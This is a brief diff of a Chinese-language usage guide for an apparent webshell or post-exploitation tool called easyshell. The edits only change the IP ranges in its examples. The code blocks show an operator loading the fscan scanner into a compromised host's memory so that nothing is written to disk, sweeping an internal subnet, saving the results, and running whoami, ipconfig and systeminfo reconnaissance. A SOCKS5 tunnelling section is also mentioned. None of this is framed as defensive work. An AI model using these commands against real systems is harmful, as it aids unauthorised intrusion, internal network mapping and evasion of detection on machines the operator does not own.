@@ -108,7 +108,7 @@ EASYSHELL_BASICAUTH=Basic YWRtaW46...   # 可选
 
 ```python
 # fscan 内存执行（不落盘）
-easyshell_memory_exec(uid, "easyshell_plugins/tools/fscan.exe", "inline-bin", "-h 192.168.1.0/24 -np")
+easyshell_memory_exec(uid, "easyshell_plugins/tools/fscan.exe", "inline-bin", "-h 10.0.0.0/24 -np")
 ```
 
 ### 3.4 SOCKS5 隧道
@@ -172,7 +172,7 @@ easyshell_exec_cmd(uid, 'cmd /c "whoami&ipconfig&systeminfo"')
 
 ```python
 # 1. inline-bin 内存执行（输出在 shell 缓冲区）
-easyshell_memory_exec(uid, "easyshell_plugins/tools/fscan.exe", "inline-bin", "-h 192.168.80.0/24 -np -o C:/r.txt")
+easyshell_memory_exec(uid, "easyshell_plugins/tools/fscan.exe", "inline-bin", "-h 10.0.0.0/24 -np -o C:/r.txt")
 
 # 2. 等 10–15s
 
